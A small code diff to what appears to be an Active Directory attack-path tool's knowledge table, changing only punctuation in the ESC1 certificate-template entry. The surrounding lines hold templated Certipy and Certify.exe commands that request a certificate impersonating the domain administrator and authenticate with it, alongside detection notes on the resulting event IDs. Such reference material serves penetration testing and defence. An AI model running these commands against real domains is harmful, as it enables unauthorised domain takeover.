@@ -89,7 +89,7 @@ export const EDGE_INTEL = {
   },
   ESC1: {
     category: "ADCS",
-    summary: "Certificate template enables EnrolleeSuppliesSubject (CT_FLAG_ENROLLEE_SUPPLIES_SUBJECT), requires no manager approval, and permits low-privilege enrollment with Client Authentication EKU — allowing arbitrary Administrator SAN impersonation.",
+    summary: "Certificate template enables EnrolleeSuppliesSubject (CT_FLAG_ENROLLEE_SUPPLIES_SUBJECT), requires no manager approval, and permits low-privilege enrollment with Client Authentication EKU - allowing arbitrary Administrator SAN impersonation.",
     linuxAbuse: (s, t) => `certipy req -u '${s}@<domain>' -p '<pass>' -ca <ca_name> -template '${t}' -upn administrator@<domain>\ncertipy auth -pfx administrator.pfx -dc-ip <dc_ip>`,
     windowsAbuse: (s, t) => `Certify.exe request /ca:<ca_fqdn>\\<ca> /template:${t} /altname:administrator`,
     opsec: "Logs Event ID 4886 / 4887 on CA (certificate requested/issued with SAN), followed by Event ID 4768 PKINIT TGT.",
